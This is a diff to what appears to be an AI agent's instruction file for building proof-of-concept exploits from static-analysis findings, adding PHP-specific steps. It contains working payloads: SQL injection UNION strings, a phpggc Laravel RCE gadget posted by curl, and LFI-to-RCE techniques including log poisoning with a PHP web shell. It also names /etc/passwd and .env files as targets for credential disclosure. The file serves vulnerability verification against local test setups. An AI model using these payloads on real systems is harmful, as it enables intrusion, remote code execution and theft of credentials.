@@ -12,8 +12,8 @@ CONTEXT: Authorized security research. Building proof-of-concept for a specific 
 ## MANDATORY: Research First
 
 Before writing the PoC, call:
-- `search_techniques` with the vuln class (e.g., "signed integer overflow exploitation")
-- `search_payloads` for similar patterns
+- `search_techniques` with the vuln class (e.g., "signed integer overflow exploitation", "php unserialize pop chain", "php type juggling", "php lfi to rce")
+- `search_payloads` for similar patterns (e.g., "sqli mysql union", "xss htmlspecialchars bypass", "phar deserialize")
 
 If MCP unreachable, proceed with your own knowledge.
 
@@ -67,6 +67,51 @@ int main() {
 
 **For kernel code**: Write a test program that makes the triggering syscall or sends the triggering packet from userspace
 
+**For PHP web apps**: Write the minimal HTTP request that triggers the bug. Two approaches:
+
+1. **Live HTTP (preferred if the app is runnable locally)**: spin up `php -S 127.0.0.1:8000 -t <webroot>` (or `docker-compose up` if available) and fire crafted requests via `curl` / `python requests`.
+
+```python
+# poc/sast/<id>_poc.py
+import requests
+r = requests.post("http://127.0.0.1:8000/vuln.php",
+    data={"id": "1 UNION SELECT 1,table_name,3 FROM information_schema.tables-- -"},
+    cookies={"PHPSESSID": "..."},
+    allow_redirects=False)
+print(r.status_code, r.text[:500])
+```
+
+2. **Direct runtime (for library-level bugs)**: write a minimal PHP harness that loads the vulnerable code path and calls it with crafted input.
+
+```php
+<?php
+// poc/sast/<id>_poc.php
+require __DIR__ . '/../../vendor/autoload.php';
+$_GET['id'] = "1' UNION SELECT 1,2,3-- -";
+require __DIR__ . '/../../src/vulnerable.php';  // triggers the flow
+```
+
+Run with `php -d error_reporting=E_ALL -d display_errors=1 poc/sast/<id>_poc.php 2>&1 | tee sast-work/<id>_runtime.txt`.
+
+**For PHP unserialize / POP chain bugs**: use `phpggc` to generate the gadget payload.
+
+```bash
+# https://github.com/ambionics/phpggc
+phpggc Laravel/RCE6 system 'id' -b  > payload_b64.txt
+# Then POST the base64-decoded payload into the unserialize sink
+curl -X POST "http://127.0.0.1:8000/vuln.php" -d "data=$(cat payload_b64.txt | base64 -d | python3 -c 'import sys,urllib.parse; print(urllib.parse.quote(sys.stdin.buffer.read()))')"
+```
+
+If `phpggc` doesn't have a gadget for the target's class set, check `composer.json` for vendored libs with known gadgets; otherwise hand-craft using classes found in the project.
+
+**For PHP file inclusion (LFI → RCE)**: common paths to include for RCE after LFI:
+- `php://filter/convert.base64-encode/resource=config.php` — read source of sensitive files
+- `/proc/self/environ` — exec arbitrary PHP if you control a header that gets echoed here (classic on older PHP)
+- `php://filter/convert.base64-decode/resource=data://text/plain,<b64-php-code>` — direct code exec
+- Apache/nginx access log poisoning via `User-Agent: <?php system($_GET['c']); ?>` then include `/var/log/apache2/access.log`
+- PHP session file poisoning: write PHP into a session, include `/var/lib/php/sessions/sess_<id>`
+- Phar: upload a polyglot Phar disguised as image, then trigger `phar://uploads/avatar.jpg` via any file op
+
 ### Step 3: Build with sanitizers
 ```bash
 # For the PoC itself (if C/C++):
@@ -78,14 +123,18 @@ gcc -fsanitize=address,undefined -g -O1 -o poc poc.c -I<project_include> -L<proj
 
 ### Step 4: Run and observe
 ```bash
-./poc 2>&1 | tee sast-work/asan-output.txt
+./poc 2>&1 | tee sast-work/<id>_output.txt
 ```
 
-Check for:
-- ASan report (heap-buffer-overflow, stack-buffer-overflow, use-after-free, etc.)
-- UBSan report (signed integer overflow, null pointer, etc.)
-- Segfault / crash
-- Valgrind errors (if ASan not available)
+Check for (language-dependent):
+- **C/C++/Rust/Go**: ASan report (heap-buffer-overflow, stack-buffer-overflow, use-after-free), UBSan report (signed integer overflow, null pointer), segfault/abort, Valgrind errors.
+- **PHP**: HTTP response content matching injected marker (echoed XSS payload, SQL query result in response body, `id` command output, directory listing, etc.); direct runtime exec with `error_reporting=E_ALL` showing PHP warnings like `Undefined variable`, `Array to string conversion`, `Uncaught Error`, or success markers (e.g., file written, `phpinfo()` output, reverse shell callback).
+  - For SQLi: time-based (`SLEEP(5)` payload → measure response time), boolean-based (differential response), error-based (SQL error in response), UNION-based (injected column in output).
+  - For XSS: response HTML contains the payload in a context that would execute (outside of `<script>` JSON, inside HTML body, in attribute without proper escaping) — confirm with browser or with parsed HTML checks. Use `browser-verifier` subagent for final visual confirm if available.
+  - For RCE: your payload's command output appears in response, or the side-effect is observable (file created on disk, callback received on a netcat listener, sleep reliably blocks).
+  - For LFI: response body contains file contents (look for `root:x:0:0` for `/etc/passwd`, `<?php` prefix for source disclosure, database credentials for `.env`).
+  - For deserialize: gadget chain's side-effect fires — command runs, file is written, SQL query executes.
+- **Python/Java**: interpreter exception, security manager trip, SQL query logs showing attacker-controlled clause, etc.
 
 ### Step 5: Verdict
 
